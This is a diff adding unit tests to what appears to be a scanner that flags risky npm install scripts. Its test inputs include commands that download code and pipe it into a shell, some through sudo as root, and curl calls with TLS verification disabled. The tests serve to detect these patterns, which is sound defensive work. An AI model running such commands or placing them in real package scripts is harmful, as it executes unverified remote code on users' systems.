@@ -44,6 +44,25 @@ test('install lifecycle scripts that run downloaded code are reported', () => {
     assert.deepEqual(rules({ postinstall: script }), ['package-script-remote-code:4'], script);
 });
 
+test('quoted script arguments preserve pipelines and curl flags on executable paths', () => {
+  const url = '"https://example.com/tool?a=1&b=2"';
+  assert.deepEqual(rules({ install: `/usr/bin/curl ${url} | sh` }), ['package-script-remote-code:4']);
+  assert.deepEqual(rules({ install: `curl.exe ${url} -k` }), ['package-script-tls-verification-disabled:4']);
+  assert.deepEqual(rules({ install: `/usr/bin/curl -o file ${url} | sh` }), []);
+  assert.deepEqual(rules({ install: 'curl "https://example.com/tool | sh "' }), []);
+});
+
+test('absolute interpreters and env or sudo wrappers still consume the downloaded program', () => {
+  for (const sink of ['/bin/sh', 'env bash', 'sudo -u root bash', '/usr/bin/env MODE=test /bin/bash']) {
+    const install = 'curl https://example.com/setup | ' + sink;
+    assert.deepEqual(rules({ install }), ['package-script-remote-code:4'], sink);
+    assert.deepEqual(rules({ install: install + ' local.sh' }), [], sink);
+  }
+  assert.deepEqual(rules({ install: '/usr/bin/curl -k https://example.com' }), [
+    'package-script-tls-verification-disabled:4',
+  ]);
+});
+
 test('scripts reached from a lifecycle script through npm run are followed', () => {
   const findings = checkPackageScripts(
     'package.json',
